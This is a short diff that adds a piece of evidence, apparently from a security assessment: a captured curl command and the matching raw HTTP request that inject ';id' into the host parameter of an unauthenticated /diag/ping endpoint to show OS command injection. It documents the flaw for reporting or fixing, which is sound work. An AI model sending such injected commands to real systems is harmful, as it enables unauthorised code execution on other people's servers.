@@ -1,0 +1,12 @@
+=== captured request (evidence) - OS command injection PoC ===
+# command used:
+curl -s "http://app.local:8080/diag/ping?host=127.0.0.1;id"
+
+# equivalent raw HTTP request:
+GET /diag/ping?host=127.0.0.1;id HTTP/1.1
+Host: app.local:8080
+User-Agent: curl/8.5.0
+Accept: */*
+Connection: close
+
+# note: no Authorization header, no session cookie - request is unauthenticated.
